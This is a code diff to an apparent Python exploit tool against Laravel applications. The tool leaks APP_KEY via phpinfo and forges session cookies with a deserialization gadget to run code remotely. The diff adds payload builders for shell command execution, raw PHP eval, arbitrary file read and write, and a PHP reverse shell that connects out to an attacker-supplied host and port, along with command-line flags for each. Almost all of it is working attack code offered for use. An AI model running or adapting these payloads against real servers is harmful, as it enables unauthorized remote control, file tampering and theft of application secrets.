@@ -359,20 +359,70 @@ def session_cookie_name(base, timeout, insecure, report=None):
     return name
 
 
-def run_command(base, app_key, command, cookie_name, timeout, insecure):
-    # forge the two cookie-session cookies, trigger the gadget, read the command output back
-    # returns None when nothing ran, meaning the target is not on cookie sessions
+def b64(text):
+    return base64.b64encode(text.encode()).decode()
+
+
+def payload_command(command):
+    # run the command as code, with stderr folded in
+    return "$OUT = shell_exec(base64_decode('%s') . ' 2>&1');" % b64(command)
+
+
+def payload_code(code):
+    # evaluate raw PHP and capture whatever it prints
+    return "ob_start(); eval(base64_decode('%s')); $OUT = ob_get_clean();" % b64(code)
+
+
+def payload_read(path):
+    return "$OUT = @file_get_contents(base64_decode('%s'));" % b64(path)
+
+
+def payload_write(content, path):
+    return (
+        "$n = @file_put_contents(base64_decode('%s'), base64_decode('%s'));"
+        " $OUT = $n === false ? 'write failed' : ('wrote ' . $n . ' bytes to ' . base64_decode('%s'));"
+        % (b64(path), b64(content), b64(path))
+    )
+
+
+def payload_shell(lhost, lport):
+    return (
+        "$s=@fsockopen(base64_decode('%s'),%d);"
+        "if($s){while(!feof($s)){"
+        "fwrite($s,'$ ');"
+        "$c=trim(fgets($s));"
+        "if($c==='exit')break;"
+        "$o=shell_exec($c.' 2>&1');"
+        "fwrite($s,$o);"
+        "}fclose($s);}"
+    ) % (b64(lhost), lport)
+
+
+def run_payload(
+    base,
+    app_key,
+    php_body,
+    cookie_name,
+    timeout,
+    insecure,
+    force=False,
+    fire_only=False,
+):
     if "base64:" not in app_key:
         return None
     key = base64.b64decode(app_key.split("base64:", 1)[1])
     opener = session(insecure)
-    marker = "hx" + secrets.token_hex(8)
-    php = "@file_put_contents(public_path(%r), shell_exec(base64_decode(%r)));" % (
-        marker + ".txt",
-        base64.b64encode(command.encode()).decode(),
-    )
+    if fire_only:
+        php = php_body + "exit;"
+    else:
+        marker = "hx" + secrets.token_hex(8)
+        php = (
+            php_body
+            + "@file_put_contents(public_path(%r), isset($OUT) ? $OUT : '');"
+            % (marker + ".txt")
+        )
     blob = native_gadget(php)
-    sid = secrets.token_hex(20)  # 40-char Laravel session id
+    sid = secrets.token_hex(20)
     data = json.dumps({"data": blob, "expires": int(time.time()) + 86400})
     cookie = "%s=%s; %s=%s" % (
         cookie_name,
@@ -384,11 +434,13 @@ def run_command(base, app_key, command, cookie_name, timeout, insecure):
         base + "/", headers={"Cookie": cookie, "User-Agent": USER_AGENT}
     )
     try:
-        opener.open(request, timeout=timeout).read()
-    except urllib.error.HTTPError:
+        opener.open(request, timeout=3 if fire_only else timeout).read()
+    except (urllib.error.HTTPError, urllib.error.URLError, OSError):
         pass
+    if fire_only:
+        return ""
     status, text = fetch(opener, base + "/" + marker + ".txt", timeout)
-    return text if status == 200 else None
+    return text if (status == 200 or force) else None
 
 
 def paint():
@@ -463,14 +515,52 @@ def main():
         help="page that shows the pagination, if the home page does not link to it",
     )
     parser.add_argument(
+        "--check",
+        action="store_true",
+        help="non-breaking check only: disclose the key but do not exploit further",
+    )
+    parser.add_argument(
         "--command",
+        "-c",
         metavar="CMD",
-        help="after disclosing the key, run CMD on a cookie-session target (see notes); needs openssl",
+        help="run CMD on a cookie-session target (needs openssl)",
+    )
+    parser.add_argument(
+        "--code",
+        metavar="PHP",
+        help="evaluate raw PHP code on a cookie-session target (needs openssl)",
+    )
+    parser.add_argument(
+        "--read-file",
+        "-r",
+        metavar="PATH",
+        help="read a file on a cookie-session target (needs openssl)",
+    )
+    parser.add_argument(
+        "--write-file",
+        "-w",
+        nargs=2,
+        metavar=("CONTENT", "PATH"),
+        help="write CONTENT to PATH on a cookie-session target (needs openssl)",
+    )
+    parser.add_argument(
+        "--shell",
+        action="store_true",
+        help="send a PHP reverse shell (requires --lhost and --lport, needs openssl)",
+    )
+    parser.add_argument("--lhost", metavar="HOST", help="listener host for --shell")
+    parser.add_argument(
+        "--lport", type=int, metavar="PORT", help="listener port for --shell"
+    )
+    parser.add_argument(
+        "--force",
+        action="store_true",
+        help="skip status-code checks when reading back payload output",
     )
     parser.add_argument(
         "--cookie-name",
         metavar="NAME",
-        help="session cookie name for --command (default: auto-detect, else laravel-session)",
+        help="session cookie name (default: auto-detect, else laravel-session)",
     )
     parser.add_argument(
         "--dump-env",
@@ -499,6 +589,9 @@ def main():
     args = parser.parse_args()
     USER_AGENT = args.user_agent
 
+    if args.shell and (not args.lhost or not args.lport):
+        parser.error("--shell requires --lhost and --lport")
+
     color = paint()
     if not args.json:
         banner(color)
@@ -524,14 +617,48 @@ def main():
     fields, extensions = php_fingerprint(info) if info else ([], [])
     env = environment(info) if info else {}
 
+    exec_mode = None
+    exec_label = None
+    php_body = None
+    fire_only = False
+    if not args.check:
+        if args.command:
+            exec_mode = "command"
+            exec_label = args.command
+            php_body = payload_command(args.command)
+        elif args.code:
+            exec_mode = "code"
+            exec_label = args.code
+            php_body = payload_code(args.code)
+        elif args.read_file:
+            exec_mode = "read-file"
+            exec_label = args.read_file
+            php_body = payload_read(args.read_file)
+        elif args.write_file:
+            exec_mode = "write-file"
+            exec_label = "%s -> %s" % (args.write_file[0], args.write_file[1])
+            php_body = payload_write(args.write_file[0], args.write_file[1])
+        elif args.shell:
+            exec_mode = "shell"
+            exec_label = "%s:%d" % (args.lhost, args.lport)
+            php_body = payload_shell(args.lhost, args.lport)
+            fire_only = True
+
     output = None
-    if key and args.command:
+    if key and php_body:
         try:
             cookie_name = args.cookie_name or session_cookie_name(
                 base, args.timeout, args.insecure, report
             )
-            output = run_command(
-                base, key, args.command, cookie_name, args.timeout, args.insecure
+            output = run_payload(
+                base,
+                key,
+                php_body,
+                cookie_name,
+                args.timeout,
+                args.insecure,
+                args.force,
+                fire_only,
             )
         except (urllib.error.URLError, OSError, RuntimeError):
             output = None
@@ -541,9 +668,9 @@ def main():
         if info is not None:
             result["php"] = dict(fields)
             result["extensions"] = extensions
-        if args.command:
-            result["command"] = args.command
-            result["command_output"] = output
+        if exec_mode:
+            result["exec_mode"] = exec_mode
+            result["exec_output"] = output
         if args.dump_env:
             result["environment"] = env
         print(json.dumps(result, indent=2))
@@ -563,7 +690,7 @@ def main():
     if key:
         print("[+] APP_KEY disclosed over HTTP: " + color(key, "yellow"))
     else:
-        print(f"[+] phpinfo() ran, but APP_KEY was not in it (config cached?)")
+        print("[+] phpinfo() ran, but APP_KEY was not in it (config cached?)")
 
     if fields:
         width = max(len(label) for label, _ in fields + [("extensions", "")])
@@ -579,14 +706,24 @@ def main():
                 + ", ".join(extensions)
             )
 
-    if args.command and output is not None:
-        print("[+] command executed over HTTP (%s):" % color(args.command, "cyan"))
+    if exec_mode == "shell" and output is not None:
+        print(
+            "[+] reverse shell payload sent to %s, check your listener on %s"
+            % (color(base, "cyan"), color(exec_label, "yellow", "bold"))
+        )
+    elif exec_mode and output is not None:
+        print(
+            "[+] %s executed over HTTP (%s):" % (exec_mode, color(exec_label, "cyan"))
+        )
         for line in output.rstrip("\n").splitlines():
             print("    " + color("\u2503 ", "grey") + color(line, "green", "bold"))
-    elif args.command:
-        print(f"[-] command did not run: target is not using cookie sessions, or the")
+    elif exec_mode:
         print(
-            f"    session cookie name is wrong (try --cookie-name). The key is still disclosed."
+            "[-] %s did not run: target is not using cookie sessions, or the"
+            % exec_mode
+        )
+        print(
+            "    session cookie name is wrong (try --cookie-name). The key is still disclosed."
         )
 
     if args.dump_env:
